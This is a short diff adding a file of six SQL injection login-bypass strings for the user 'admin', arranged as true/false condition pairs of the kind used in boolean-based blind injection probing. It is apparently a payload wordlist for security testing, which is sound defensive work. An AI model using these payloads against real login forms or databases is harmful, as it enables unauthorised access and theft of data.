@@ -1,0 +1,6 @@
+admin' OR 1=1-- 
+admin' OR 1=2-- 
+admin' OR 'a'='a'-- 
+admin' OR 'a'='b'-- 
+admin' OR 5>3-- 
+admin' OR 3>5-- 
